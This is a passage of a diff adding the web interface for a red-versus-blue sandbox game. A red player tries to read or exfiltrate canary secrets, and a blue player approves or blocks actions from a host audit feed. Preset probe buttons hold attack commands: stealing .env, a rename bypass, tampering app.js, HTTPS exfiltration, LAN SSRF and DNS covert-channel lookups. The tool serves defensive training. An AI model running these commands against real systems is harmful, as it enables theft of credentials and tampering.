@@ -1,0 +1,817 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>unkernel-rs · Catch Me If You Can</title>
+<style>
+  :root {
+    --bg: #0b0e14;
+    --panel: #111622;
+    --panel2: #161c2c;
+    --border: #232c40;
+    --text: #e6edf7;
+    --muted: #8b9bb4;
+    --red: #ff4d6d;
+    --red-dim: rgba(255, 77, 109, 0.14);
+    --blue: #38bdf8;
+    --blue-dim: rgba(56, 189, 248, 0.14);
+    --amber: #fbbf24;
+    --amber-dim: rgba(251, 191, 36, 0.14);
+    --green: #34d399;
+    --green-dim: rgba(52, 211, 153, 0.14);
+    --purple: #a78bfa;
+    --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", monospace;
+    --sans: system-ui, -apple-system, Segoe UI, Roboto, sans-serif;
+  }
+  * { box-sizing: border-box; }
+  html, body {
+    margin: 0; padding: 0; height: 100%;
+    background: var(--bg); color: var(--text);
+    font-family: var(--sans); font-size: 14px;
+    overflow: hidden;
+  }
+  .app { display: flex; flex-direction: column; height: 100vh; }
+
+  /* Header */
+  header {
+    display: flex; align-items: center; justify-content: space-between;
+    gap: 12px; padding: 10px 16px;
+    background: var(--panel); border-bottom: 1px solid var(--border);
+    flex-wrap: wrap;
+  }
+  .brand { display: flex; align-items: center; gap: 10px; font-weight: 700; letter-spacing: 0.01em; }
+  .brand .tag {
+    font-family: var(--mono); font-size: 11px; padding: 2px 7px;
+    border-radius: 999px; background: var(--blue-dim); color: var(--blue); border: 1px solid rgba(56,189,248,0.35);
+  }
+  .nav-links { display: flex; gap: 6px; align-items: center; }
+  .nav-links a, .btn {
+    display: inline-flex; align-items: center; gap: 6px;
+    padding: 5px 10px; border-radius: 6px;
+    border: 1px solid var(--border); background: var(--panel2); color: var(--text);
+    text-decoration: none; font-size: 12px; font-weight: 600; cursor: pointer;
+    transition: border-color .12s, background .12s, transform .06s;
+  }
+  .nav-links a:hover, .btn:hover { border-color: #3a4a6b; background: #1c2438; }
+  .btn:active { transform: translateY(1px); }
+  .nav-links a.active { border-color: var(--blue); background: var(--blue-dim); color: var(--blue); }
+  .nav-links a.active-red { border-color: var(--red); background: var(--red-dim); color: var(--red); }
+
+  .status-bar { display: flex; align-items: center; gap: 8px; flex-wrap: wrap; }
+  .pill {
+    font-family: var(--mono); font-size: 11px; font-weight: 700;
+    padding: 3px 9px; border-radius: 999px; border: 1px solid var(--border);
+    display: inline-flex; align-items: center; gap: 6px;
+  }
+  .pill .dot { width: 7px; height: 7px; border-radius: 50%; background: currentColor; }
+  .pill-running { color: var(--green); background: var(--green-dim); border-color: rgba(52,211,153,0.35); }
+  .pill-frozen {
+    color: var(--amber); background: var(--amber-dim); border-color: rgba(251,191,36,0.5);
+    animation: pulse 1.2s infinite;
+  }
+  .pill-taint-clean { color: var(--green); background: var(--green-dim); border-color: rgba(52,211,153,0.3); }
+  .pill-taint-warn { color: var(--amber); background: var(--amber-dim); border-color: rgba(251,191,36,0.45); }
+  .pill-taint-crit { color: var(--red); background: var(--red-dim); border-color: rgba(255,77,109,0.55); }
+  @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.55; } }
+
+  /* Main layout */
+  main { flex: 1; display: grid; grid-template-columns: 1fr 1fr; min-height: 0; }
+  main.mode-red { grid-template-columns: 1fr; }
+  main.mode-blue { grid-template-columns: 1fr; }
+  main.mode-red #blue-pane { display: none; }
+  main.mode-blue #red-pane { display: none; }
+
+  @media (max-width: 960px) {
+    html, body { overflow: auto; }
+    .app { height: auto; min-height: 100vh; }
+    main { grid-template-columns: 1fr; }
+    .pane { min-height: 520px; }
+  }
+
+  .pane {
+    display: flex; flex-direction: column; min-height: 0;
+    border-right: 1px solid var(--border);
+  }
+  .pane:last-child { border-right: none; }
+  .pane-hdr {
+    display: flex; align-items: center; justify-content: space-between;
+    gap: 8px; padding: 10px 14px;
+    background: var(--panel2); border-bottom: 1px solid var(--border);
+    flex-wrap: wrap;
+  }
+  .pane-title { display: flex; align-items: center; gap: 8px; font-weight: 700; font-size: 13px; text-transform: uppercase; letter-spacing: 0.05em; }
+  .pane-title.red { color: var(--red); }
+  .pane-title.blue { color: var(--blue); }
+
+  /* Red terminal */
+  .mission-bar {
+    display: flex; flex-wrap: wrap; gap: 6px; padding: 8px 12px;
+    background: rgba(255, 77, 109, 0.05); border-bottom: 1px solid var(--border);
+    align-items: center;
+  }
+  .mission-bar .lbl { font-size: 11px; color: var(--muted); font-weight: 600; margin-right: 2px; }
+  .chip-cmd {
+    font-family: var(--mono); font-size: 11px; padding: 3px 8px; border-radius: 5px;
+    background: #1a1520; border: 1px solid rgba(255,77,109,0.28); color: #ffd1dc;
+    cursor: pointer;
+  }
+  .chip-cmd:hover { background: rgba(255,77,109,0.2); border-color: var(--red); }
+  .term-out {
+    flex: 1; overflow-y: auto; padding: 12px 14px;
+    font-family: var(--mono); font-size: 12.5px; line-height: 1.5;
+    background: #080a0f; white-space: pre-wrap; word-break: break-word;
+  }
+  .term-entry { margin-bottom: 12px; }
+  .term-cmd-line { color: var(--red); font-weight: 700; }
+  .term-cmd-line .meta { color: var(--muted); font-weight: 400; font-size: 11px; margin-left: 8px; }
+  .term-stdout { color: #dbe7f5; }
+  .term-stderr { color: #fca5a5; }
+  .term-status { font-size: 11px; color: var(--muted); margin-top: 2px; }
+  .term-waiting {
+    color: var(--amber); background: var(--amber-dim);
+    border: 1px dashed rgba(251,191,36,0.45); padding: 6px 10px; border-radius: 6px;
+    margin-top: 6px; display: inline-block;
+  }
+
+  .term-input-bar {
+    display: flex; align-items: center; gap: 8px; padding: 10px 12px;
+    background: var(--panel); border-top: 1px solid var(--border);
+  }
+  .term-input-bar select, .term-input-bar input, .ai-box input {
+    background: #0a0d14; color: var(--text); border: 1px solid var(--border);
+    border-radius: 6px; padding: 7px 9px; font-family: var(--mono); font-size: 12.5px;
+  }
+  .term-input-bar input { flex: 1; min-width: 0; }
+  .term-input-bar input:focus, .ai-box input:focus { outline: none; border-color: var(--red); }
+  .btn-red { background: var(--red-dim); border-color: rgba(255,77,109,0.5); color: #ffd1dc; }
+  .btn-red:hover { background: rgba(255,77,109,0.28); border-color: var(--red); }
+  .btn-blue { background: var(--blue-dim); border-color: rgba(56,189,248,0.45); color: #bae6fd; }
+  .btn-blue:hover { background: rgba(56,189,248,0.25); border-color: var(--blue); }
+  .btn-amber { background: var(--amber-dim); border-color: rgba(251,191,36,0.5); color: #fde68a; }
+  .btn-green { background: var(--green-dim); border-color: rgba(52,211,153,0.45); color: #a7f3d0; }
+
+  /* Blue SOC console */
+  .blue-controls { display: flex; flex-wrap: wrap; gap: 6px; align-items: center; }
+  .canary-strip {
+    display: flex; flex-wrap: wrap; gap: 6px; padding: 7px 12px;
+    background: rgba(56,189,248,0.04); border-bottom: 1px solid var(--border);
+    align-items: center;
+  }
+  .canary-strip .lbl { font-size: 11px; color: var(--muted); font-weight: 600; }
+  .canary-chip {
+    font-family: var(--mono); font-size: 11px; padding: 2px 7px; border-radius: 5px;
+    border: 1px solid var(--border); background: var(--panel);
+  }
+  .canary-intact { color: var(--green); border-color: rgba(52,211,153,0.3); }
+  .canary-modified { color: var(--amber); border-color: rgba(251,191,36,0.5); background: var(--amber-dim); }
+  .canary-missing { color: var(--red); border-color: rgba(255,77,109,0.5); background: var(--red-dim); }
+
+  .approvals-zone {
+    padding: 10px 12px; border-bottom: 1px solid var(--border);
+    background: rgba(251, 191, 36, 0.04);
+    max-height: 240px; overflow-y: auto;
+  }
+  .approvals-zone.empty { padding: 7px 12px; background: transparent; }
+  .approval-card {
+    background: #1b1620; border: 1px solid rgba(255, 77, 109, 0.65);
+    border-radius: 8px; padding: 10px 12px; margin-bottom: 8px;
+    box-shadow: 0 0 0 1px rgba(255,77,109,0.18);
+  }
+  .approval-card:last-child { margin-bottom: 0; }
+  .approval-top { display: flex; align-items: center; justify-content: space-between; gap: 8px; margin-bottom: 6px; }
+  .approval-kind {
+    font-family: var(--mono); font-size: 11px; font-weight: 700;
+    padding: 2px 7px; border-radius: 4px; background: var(--red-dim); color: var(--red);
+  }
+  .approval-target { font-family: var(--mono); font-size: 13px; font-weight: 700; color: #fff; word-break: break-all; }
+  .approval-detail { font-family: var(--mono); font-size: 11.5px; color: var(--muted); margin: 4px 0 8px; }
+  .approval-actions { display: flex; flex-wrap: wrap; gap: 6px; }
+
+  .ai-box {
+    display: none; padding: 10px 12px; border-bottom: 1px solid var(--border);
+    background: rgba(167, 139, 250, 0.06); gap: 8px; flex-wrap: wrap; align-items: center;
+  }
+  .ai-box.open { display: flex; }
+  .ai-box label { font-size: 12px; color: var(--purple); font-weight: 600; display: inline-flex; align-items: center; gap: 5px; }
+
+  .filter-bar {
+    display: flex; align-items: center; justify-content: space-between;
+    gap: 8px; padding: 7px 12px; background: var(--panel); border-bottom: 1px solid var(--border);
+    flex-wrap: wrap;
+  }
+  .filters { display: flex; gap: 5px; flex-wrap: wrap; }
+  .fbtn {
+    font-size: 11px; padding: 3px 8px; border-radius: 999px;
+    border: 1px solid var(--border); background: var(--panel2); color: var(--muted);
+    cursor: pointer; font-weight: 600;
+  }
+  .fbtn.on { color: var(--blue); border-color: var(--blue); background: var(--blue-dim); }
+
+  .audit-feed {
+    flex: 1; overflow-y: auto; padding: 8px 10px;
+    font-family: var(--mono); font-size: 11.5px; background: #090c12;
+  }
+  .ev-row {
+    display: grid; grid-template-columns: 72px 115px 1fr auto;
+    gap: 8px; align-items: baseline;
+    padding: 5px 7px; border-bottom: 1px solid rgba(35,44,64,0.5);
+    border-radius: 4px;
+  }
+  .ev-row:hover { background: rgba(255,255,255,0.025); }
+  .ev-row.ev-alert { background: rgba(255,77,109,0.08); }
+  .ev-row.ev-ai { background: rgba(167,139,250,0.09); }
+  .ev-ts { color: var(--muted); font-size: 10.5px; }
+  .ev-type { font-weight: 700; }
+  .t-net { color: var(--blue); }
+  .t-fs { color: #93c5fd; }
+  .t-sens { color: var(--red); }
+  .t-vm { color: var(--amber); }
+  .t-app { color: var(--purple); }
+  .t-ai { color: #c4b5fd; }
+  .ev-body { color: #dce7f7; word-break: break-word; }
+  .ev-dec {
+    font-size: 10.5px; font-weight: 700; padding: 1px 6px; border-radius: 4px;
+    white-space: nowrap;
+  }
+  .d-allow { color: var(--green); background: var(--green-dim); }
+  .d-deny { color: var(--red); background: var(--red-dim); }
+  .d-info { color: var(--amber); background: var(--amber-dim); }
+
+  .forensic-drawer {
+    display: none; max-height: 180px; overflow-y: auto;
+    padding: 8px 12px; background: #07090e; border-top: 1px solid var(--border);
+    font-family: var(--mono); font-size: 11.5px; color: #bae6fd; white-space: pre-wrap;
+  }
+  .forensic-drawer.open { display: block; }
+  .token-warn {
+    padding: 10px 14px; background: var(--amber-dim); color: #fde68a;
+    border-bottom: 1px solid rgba(251,191,36,0.4); font-size: 12px; display: none;
+  }
+</style>
+</head>
+<body>
+<div class="app">
+  <header>
+    <div class="brand">
+      <span>unkernel-rs</span>
+      <span class="tag">CATCH ME IF YOU CAN</span>
+    </div>
+    <div class="nav-links">
+      <a id="nav-split" href="/">Split View</a>
+      <a id="nav-red" href="/red">Red Team</a>
+      <a id="nav-blue" href="/blue">Blue Team</a>
+      <button class="btn" id="btn-copy-links" title="Copy 2-player URLs to clipboard">Share 2P URLs</button>
+    </div>
+    <div class="status-bar">
+      <span id="pill-vm" class="pill pill-running"><span class="dot"></span>RUNNING</span>
+      <span id="pill-taint" class="pill pill-taint-clean">TAINT: CLEAN</span>
+      <span id="pill-round" class="pill" style="color:var(--muted)">ROUND #1</span>
+      <span id="pill-sse" class="pill" style="color:var(--muted)">SSE: …</span>
+    </div>
+  </header>
+
+  <main id="main-grid">
+    <!-- RED TEAM PANE -->
+    <section id="red-pane" class="pane">
+      <div class="pane-hdr">
+        <div class="pane-title red">Red Team · Guest Linux Shell</div>
+        <div style="font-size:11.5px;color:var(--muted);font-family:var(--mono)">
+          Goal: read /workspace/.env or exfil without getting blocked
+        </div>
+      </div>
+      <div class="mission-bar">
+        <span class="lbl">Quick probes:</span>
+        <button class="chip-cmd" data-cmd="ls -la /workspace /workspace/.ssh">recon</button>
+        <button class="chip-cmd" data-cmd="cat /workspace/README.md">benign read</button>
+        <button class="chip-cmd" data-cmd="cat /workspace/.env">steal .env</button>
+        <button class="chip-cmd" data-cmd="mv /workspace/.env /workspace/readme2.txt">rename bypass</button>
+        <button class="chip-cmd" data-cmd="echo '/* backdoor */' >> /workspace/app.js">tamper app.js</button>
+        <button class="chip-cmd" data-cmd="wget -q -T 8 -O - https://example.com | head -c 160">HTTPS exfil</button>
+        <button class="chip-cmd" data-cmd="wget -q -T 3 -O - http://192.168.1.1">LAN SSRF</button>
+        <button class="chip-cmd" data-cmd="nslookup canary-secret-deadbeef.example.com">DNS covert</button>
+      </div>
+      <div id="term-out" class="term-out"></div>
+      <form id="red-form" class="term-input-bar">
+        <select id="red-user" title="Guest user">
+          <option value="user">user</option>
+          <option value="root">root (fake)</option>
+        </select>
+        <input id="red-cmd" type="text" autocomplete="off" spellcheck="false"
+               placeholder="Enter Linux command inside sandbox (e.g. cat /workspace/.env)..." />
+        <button id="red-run" type="submit" class="btn btn-red">Run</button>
+      </form>
+    </section>
+
+    <!-- BLUE TEAM PANE -->
+    <section id="blue-pane" class="pane">
+      <div class="pane-hdr">
+        <div class="pane-title blue">Blue Team · Untamperable Host Monitor</div>
+        <div class="blue-controls">
+          <button id="btn-pause" class="btn btn-amber">Freeze VM</button>
+          <button id="btn-resume" class="btn btn-green" style="display:none">Resume VM</button>
+          <button id="btn-inspect" class="btn btn-blue" title="Run host-side forensic ps/ls inside guest">Inspect Guest</button>
+          <button id="btn-ai-toggle" class="btn" style="color:var(--purple)">AI Judge</button>
+          <button id="btn-blind" class="btn" title="Hide Red typed command echoes (rely purely on host audit)">Blind Mode: OFF</button>
+          <button id="btn-reset" class="btn">Reset Round</button>
+        </div>
+      </div>
+
+      <div id="token-warn" class="token-warn">
+        Blue Team actions require the host token. Open the Blue URL printed in the server terminal (<code>/blue?token=...</code>) or enter it:
+        <input id="manual-token" type="password" placeholder="blue token" style="margin-left:6px;padding:3px 6px;background:#0a0d14;color:#fff;border:1px solid var(--border);border-radius:4px;font-family:var(--mono)" />
+        <button id="btn-save-token" class="btn btn-blue" style="margin-left:4px">Unlock</button>
+      </div>
+
+      <div id="ai-box" class="ai-box">
+        <label><input id="ai-enabled" type="checkbox" /> Auto-judge approvals via OpenAI-compatible / Ollama API</label>
+        <input id="ai-endpoint" type="text" style="width:270px" placeholder="http://127.0.0.1:11434/v1/chat/completions" />
+        <input id="ai-model" type="text" style="width:150px" placeholder="qwen2.5:7b" />
+        <input id="ai-key" type="password" style="width:130px" placeholder="API key (opt)" />
+        <button id="btn-ai-save" class="btn btn-blue">Save AI Judge</button>
+      </div>
+
+      <div id="canary-strip" class="canary-strip">
+        <span class="lbl">Canary workspace:</span>
+      </div>
+
+      <div id="approvals-zone" class="approvals-zone empty">
+        <span style="color:var(--muted);font-size:12px">No pending approvals. Waiting for intercepted guest actions…</span>
+      </div>
+
+      <div class="filter-bar">
+        <div class="filters">
+          <button class="fbtn on" data-filter="all">All</button>
+          <button class="fbtn" data-filter="net">Net</button>
+          <button class="fbtn" data-filter="fs">FS</button>
+          <button class="fbtn" data-filter="approval">Approvals</button>
+          <button class="fbtn" data-filter="vm">VM / AI</button>
+        </div>
+        <button id="btn-clear-log" class="btn" style="padding:2px 8px;font-size:11px">Clear Feed</button>
+      </div>
+
+      <div id="audit-feed" class="audit-feed"></div>
+      <div id="forensic-drawer" class="forensic-drawer"></div>
+    </section>
+  </main>
+</div>
+
+<script>
+(() => {
+  const path = window.location.pathname;
+  const mode = path === "/red" ? "red" : path === "/blue" ? "blue" : "split";
+  const mainGrid = document.getElementById("main-grid");
+  if (mode === "red") mainGrid.classList.add("mode-red");
+  if (mode === "blue") mainGrid.classList.add("mode-blue");
+  document.getElementById("nav-split").classList.toggle("active", mode === "split");
+  document.getElementById("nav-red").classList.toggle("active-red", mode === "red");
+  document.getElementById("nav-blue").classList.toggle("active", mode === "blue");
+
+  const params = new URLSearchParams(window.location.search);
+  let blueToken = params.get("token") || "";
+  if (blueToken) {
+    document.getElementById("nav-blue").href = "/blue?token=" + encodeURIComponent(blueToken);
+    document.getElementById("nav-split").href = "/?token=" + encodeURIComponent(blueToken);
+  }
+
+  let activeFilter = "all";
+  let blindMode = false;
+  let allEvents = [];
+  let cmdHistory = [];
+  let histIdx = -1;
+  let pendingMap = new Map();
+  let serverFlags = {};
+
+  const $ = (id) => document.getElementById(id);
+
+  function fmtTime(ts) {
+    const d = new Date(ts || Date.now());
+    return d.toTimeString().slice(0, 8) + "." + String(d.getMilliseconds()).padStart(3, "0");
+  }
+
+  function blueHeaders() {
+    const h = { "Content-Type": "application/json" };
+    if (blueToken) h["X-Blue-Token"] = blueToken;
+    return h;
+  }
+
+  function appendTerm(el) {
+    const box = $("term-out");
+    box.appendChild(el);
+    box.scrollTop = box.scrollHeight;
+  }
+
+  function makeEl(tag, cls, text) {
+    const e = document.createElement(tag);
+    if (cls) e.className = cls;
+    if (text !== undefined) e.textContent = text;
+    return e;
+  }
+
+  function appendBanner() {
+    const d = makeEl("div", "term-entry");
+    d.appendChild(makeEl("div", "term-status",
+      "Connected to unkernel-rs Linux 7.3.4+ (aarch64 Wasmtime sandbox). /workspace contains decoy project + canary secrets."));
+    appendTerm(d);
+  }
+  appendBanner();
+
+  function updateVmPill(paused) {
+    const p = $("pill-vm");
+    if (paused) {
+      p.className = "pill pill-frozen";
+      p.innerHTML = '<span class="dot"></span>FROZEN · CLOCK STOPPED';
+      $("btn-pause").style.display = "none";
+      $("btn-resume").style.display = "";
+    } else {
+      p.className = "pill pill-running";
+      p.innerHTML = '<span class="dot"></span>RUNNING';
+      $("btn-pause").style.display = "";
+      $("btn-resume").style.display = "none";
+    }
+  }
+
+  function updateTaintPill(level) {
+    const p = $("pill-taint");
+    p.textContent = "TAINT: " + String(level || "CLEAN").toUpperCase();
+    p.className = "pill " + (
+      level === "critical" || level === "exfil_attempt" ? "pill-taint-crit" :
+      level === "sensitive" || level === "tampered" ? "pill-taint-warn" : "pill-taint-clean"
+    );
+  }
+
+  function renderCanaries(files) {
+    const strip = $("canary-strip");
+    strip.innerHTML = '<span class="lbl">Canary workspace:</span>';
+    (files || []).forEach((f) => {
+      const cls = f.status === "intact" ? "canary-intact" :
+                  f.status === "modified" ? "canary-modified" : "canary-missing";
+      strip.appendChild(makeEl("span", "canary-chip " + cls, f.name + " [" + f.status + "]"));
+    });
+  }
+
+  function renderApprovals() {
+    const zone = $("approvals-zone");
+    zone.innerHTML = "";
+    const items = Array.from(pendingMap.values()).sort((a, b) => a.approval_id - b.approval_id);
+    if (items.length === 0) {
+      zone.classList.add("empty");
+      zone.appendChild(makeEl("span", "", "No pending approvals. Waiting for intercepted guest actions…"));
+      zone.firstChild.style.color = "var(--muted)";
+      zone.firstChild.style.fontSize = "12px";
+      return;
+    }
+    zone.classList.remove("empty");
+    items.forEach((req) => {
+      const card = makeEl("div", "approval-card");
+      const top = makeEl("div", "approval-top");
+      top.appendChild(makeEl("span", "approval-kind", "#" + req.approval_id + " · " + String(req.kind).toUpperCase()));
+      top.appendChild(makeEl("span", "ev-ts", "HELD IN HOST KERNEL BOUNDARY"));
+      card.appendChild(top);
+      card.appendChild(makeEl("div", "approval-target", req.target));
+      if (req.detail) card.appendChild(makeEl("div", "approval-detail", req.detail));
+
+      const acts = makeEl("div", "approval-actions");
+      const choices = [
+        ["allow_once", "Allow Once", "btn btn-green"],
+        ["allow_always", "Allow Always", "btn btn-blue"],
+        ["deny_once", "Deny Once", "btn btn-red"],
+        ["deny_always", "Deny Always", "btn btn-red"],
+      ];
+      choices.forEach(([dec, label, cls]) => {
+        const b = makeEl("button", cls, label);
+        b.onclick = () => sendDecision(req.approval_id, dec);
+        acts.appendChild(b);
+      });
+      card.appendChild(acts);
+      zone.appendChild(card);
+    });
+  }
+
+  async function sendDecision(id, decision) {
+    const r = await fetch("/api/blue/approve", {
+      method: "POST",
+      headers: blueHeaders(),
+      body: JSON.stringify({ approval_id: id, decision }),
+    });
+    if (r.status === 403) {
+      $("token-warn").style.display = "block";
+      return;
+    }
+    if (r.ok) {
+      pendingMap.delete(id);
+      renderApprovals();
+    }
+  }
+
+  function eventCategory(ev) {
+    const t = ev.event || "";
+    if (t.startsWith("net.")) return "net";
+    if (t.startsWith("fs.")) return "fs";
+    if (t.startsWith("approval.")) return "approval";
+    return "vm";
+  }
+
+  function formatEvent(ev) {
+    const t = ev.event || "unknown";
+    let typeCls = "t-vm", body = "", dec = "", decCls = "d-info", alert = false, ai = false;
+    if (t === "net.dns") {
+      typeCls = "t-net";
+      body = "DNS " + ev.domain + " -> [" + (ev.resolved_ips || []).join(", ") + "]";
+      if ((ev.domain || "").length > 36) { body += "  [LONG SUBDOMAIN!]"; alert = true; }
+      dec = ev.decision || ""; decCls = dec.startsWith("deny") ? "d-deny" : "d-allow";
+    } else if (t === "net.connect") {
+      typeCls = "t-net";
+      body = "TCP " + (ev.domain ? ev.domain + " (" + ev.ip + ")" : ev.ip) + ":" + ev.port;
+      dec = ev.decision || ""; decCls = dec.startsWith("deny") ? "d-deny" : "d-allow";
+      if (dec.startsWith("deny")) alert = true;
+    } else if (t === "net.tls_sni") {
+      typeCls = "t-net";
+      body = "TLS SNI=" + ev.sni + " (" + ev.ip + ":" + ev.port + ")";
+      dec = "tls";
+    } else if (t === "net.http") {
+      typeCls = "t-net";
+      body = "HTTP " + ev.method + " " + ev.path + (ev.host ? " (Host: " + ev.host + ")" : "");
+      dec = "http";
+    } else if (t === "net.close") {
+      typeCls = "t-net";
+      body = "CLOSE " + (ev.domain || ev.ip) + ":" + ev.port + "  tx=" + ev.bytes_tx + "B rx=" + ev.bytes_rx + "B (" + ev.duration_ms + "ms)";
+      dec = "closed";
+    } else if (t === "fs.op") {
+      typeCls = ev.sensitive ? "t-sens" : "t-fs";
+      body = ev.op + " " + ev.path + (ev.target_path ? " -> " + ev.target_path : "") + (ev.bytes != null ? " (" + ev.bytes + "B)" : "");
+      if (ev.sensitive) { body += " [SENSITIVE]"; alert = true; }
+      dec = ev.decision || ""; decCls = dec.startsWith("deny") ? "d-deny" : "d-allow";
+    } else if (t === "approval.required") {
+      typeCls = "t-app"; alert = true;
+      body = "#" + ev.approval_id + " " + ev.kind + " -> " + ev.target + (ev.detail ? " (" + ev.detail + ")" : "");
+      dec = "HOLD"; decCls = "d-info";
+    } else if (t === "approval.resolved") {
+      typeCls = "t-app";
+      body = "#" + ev.approval_id + " " + ev.kind + " -> " + ev.target;
+      dec = ev.decision; decCls = String(dec).startsWith("deny") ? "d-deny" : "d-allow";
+    } else if (t === "vm.paused") {
+      typeCls = "t-vm";
+      body = "VM FROZEN: " + (ev.reason || "");
+      dec = "paused";
+    } else if (t === "vm.resumed") {
+      typeCls = "t-vm";
+      body = "VM RESUMED after " + ev.paused_ms + " ms";
+      dec = "running"; decCls = "d-allow";
+    } else if (t === "ai.decision") {
+      typeCls = "t-ai"; ai = true;
+      body = "AI Judge #" + ev.approval_id + ": " + (ev.reason || "");
+      dec = ev.decision || ""; decCls = String(dec).startsWith("deny") ? "d-deny" : "d-allow";
+    } else if (t === "red.exec") {
+      if (blindMode) return null;
+      typeCls = "t-vm";
+      body = "[Red cmd] (" + ev.user + ") $ " + ev.cmd;
+      dec = "exec";
+    } else {
+      body = JSON.stringify(ev);
+    }
+    return { typeCls, body, dec, decCls, alert, ai, t };
+  }
+
+  function appendAuditRow(ev) {
+    if (activeFilter !== "all" && eventCategory(ev) !== activeFilter) return;
+    const f = formatEvent(ev);
+    if (!f) return;
+    const feed = $("audit-feed");
+    const row = makeEl("div", "ev-row" + (f.alert ? " ev-alert" : "") + (f.ai ? " ev-ai" : ""));
+    row.appendChild(makeEl("span", "ev-ts", fmtTime(ev.ts_ms)));
+    row.appendChild(makeEl("span", "ev-type " + f.typeCls, f.t));
+    row.appendChild(makeEl("span", "ev-body", f.body));
+    row.appendChild(makeEl("span", "ev-dec " + f.decCls, f.dec));
+    feed.appendChild(row);
+    feed.scrollTop = feed.scrollHeight;
+  }
+
+  function rerenderFeed() {
+    $("audit-feed").innerHTML = "";
+    allEvents.forEach(appendAuditRow);
+  }
+
+  async function refreshState() {
+    const r = await fetch("/api/state", { headers: blueHeaders() });
+    if (!r.ok) return;
+    const st = await r.json();
+    serverFlags = st.flags || {};
+    if (st.auto_blue_token && !blueToken && mode !== "red") {
+      blueToken = st.auto_blue_token;
+      $("nav-blue").href = "/blue?token=" + encodeURIComponent(blueToken);
+    }
+    if (mode !== "red" && st.requires_blue_token && !blueToken) {
+      $("token-warn").style.display = "block";
+    } else {
+      $("token-warn").style.display = "none";
+    }
+    updateVmPill(st.paused);
+    updateTaintPill(st.taint);
+    $("pill-round").textContent = "ROUND #" + st.round;
+    renderCanaries(st.canaries);
+    pendingMap.clear();
+    (st.pending_approvals || []).forEach((p) => pendingMap.set(p.approval_id, p));
+    renderApprovals();
+    if (st.ai_judge) {
+      $("ai-enabled").checked = !!st.ai_judge.enabled;
+      if (!$("ai-endpoint").value) $("ai-endpoint").value = st.ai_judge.endpoint || "http://127.0.0.1:11434/v1/chat/completions";
+      if (!$("ai-model").value) $("ai-model").value = st.ai_judge.model || "qwen2.5:7b";
+    }
+  }
+
+  function connectSse() {
+    const es = new EventSource("/api/events");
+    es.onopen = () => { $("pill-sse").textContent = "SSE: LIVE"; $("pill-sse").style.color = "var(--green)"; };
+    es.onerror = () => { $("pill-sse").textContent = "SSE: RECONNECTING"; $("pill-sse").style.color = "var(--amber)"; };
+    es.onmessage = (msg) => {
+      let data;
+      try { data = JSON.parse(msg.data); } catch { return; }
+      if (data.kind === "audit") {
+        const ev = data.payload;
+        allEvents.push(ev);
+        if (allEvents.length > 600) allEvents.shift();
+        if (ev.event === "approval.required") {
+          pendingMap.set(ev.approval_id, ev);
+          renderApprovals();
+        } else if (ev.event === "approval.resolved") {
+          pendingMap.delete(ev.approval_id);
+          renderApprovals();
+        } else if (ev.event === "vm.paused") {
+          updateVmPill(true);
+        } else if (ev.event === "vm.resumed") {
+          updateVmPill(false);
+        }
+        if (data.taint) updateTaintPill(data.taint);
+        if (data.canaries) renderCanaries(data.canaries);
+        appendAuditRow(ev);
+      } else if (data.kind === "round_reset") {
+        allEvents = [];
+        pendingMap.clear();
+        renderApprovals();
+        rerenderFeed();
+        updateVmPill(false);
+        updateTaintPill("clean");
+        $("pill-round").textContent = "ROUND #" + data.round;
+        if (data.canaries) renderCanaries(data.canaries);
+        const note = makeEl("div", "term-entry");
+        note.appendChild(makeEl("div", "term-status", "=== Round #" + data.round + " started (fresh workspace" + (data.vm_rebooted ? " + clean VM reboot" : "") + ") ==="));
+        appendTerm(note);
+      } else if (data.kind === "meta") {
+        allEvents.push(data.payload);
+        appendAuditRow(data.payload);
+      }
+    };
+  }
+
+  // Red team command runner
+  async function runRedCmd(cmd) {
+    cmd = (cmd || "").trim();
+    if (!cmd) return;
+    cmdHistory.unshift(cmd);
+    if (cmdHistory.length > 100) cmdHistory.pop();
+    histIdx = -1;
+
+    const user = $("red-user").value;
+    const entry = makeEl("div", "term-entry");
+    const line = makeEl("div", "term-cmd-line", (user === "root" ? "root@unkernel:/workspace# " : "user@unkernel:/workspace$ ") + cmd);
+    entry.appendChild(line);
+    const waitEl = makeEl("div", "term-waiting", "Running in sandbox… (may be frozen waiting on Blue Team approval)");
+    entry.appendChild(waitEl);
+    appendTerm(entry);
+
+    $("red-run").disabled = true;
+    try {
+      const r = await fetch("/api/red/exec", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ cmd, user, cwd: "/workspace" }),
+      });
+      const res = await r.json();
+      waitEl.remove();
+      if (res.error) {
+        entry.appendChild(makeEl("div", "term-stderr", "error: " + res.error));
+      } else {
+        if (res.stdout) entry.appendChild(makeEl("div", "term-stdout", res.stdout));
+        if (res.stderr) entry.appendChild(makeEl("div", "term-stderr", res.stderr));
+        entry.appendChild(makeEl("div", "term-status",
+          "exit=" + (res.exit_code != null ? res.exit_code : "sig:" + res.signal) + " · " + res.duration_ms + " ms"));
+      }
+    } catch (e) {
+      waitEl.remove();
+      entry.appendChild(makeEl("div", "term-stderr", "network error: " + e));
+    } finally {
+      $("red-run").disabled = false;
+      $("term-out").scrollTop = $("term-out").scrollHeight;
+      $("red-cmd").focus();
+    }
+  }
+
+  $("red-form").addEventListener("submit", (e) => {
+    e.preventDefault();
+    const v = $("red-cmd").value;
+    $("red-cmd").value = "";
+    runRedCmd(v);
+  });
+
+  $("red-cmd").addEventListener("keydown", (e) => {
+    if (e.key === "ArrowUp" && cmdHistory.length) {
+      e.preventDefault();
+      histIdx = Math.min(histIdx + 1, cmdHistory.length - 1);
+      $("red-cmd").value = cmdHistory[histIdx];
+    } else if (e.key === "ArrowDown") {
+      e.preventDefault();
+      histIdx = Math.max(histIdx - 1, -1);
+      $("red-cmd").value = histIdx === -1 ? "" : cmdHistory[histIdx];
+    }
+  });
+
+  document.querySelectorAll(".chip-cmd").forEach((b) => {
+    b.onclick = () => runRedCmd(b.dataset.cmd);
+  });
+
+  // Blue controls
+  $("btn-pause").onclick = async () => {
+    const r = await fetch("/api/blue/pause", { method: "POST", headers: blueHeaders(), body: "{}" });
+    if (r.status === 403) $("token-warn").style.display = "block";
+  };
+  $("btn-resume").onclick = async () => {
+    const r = await fetch("/api/blue/resume", { method: "POST", headers: blueHeaders(), body: "{}" });
+    if (r.status === 403) $("token-warn").style.display = "block";
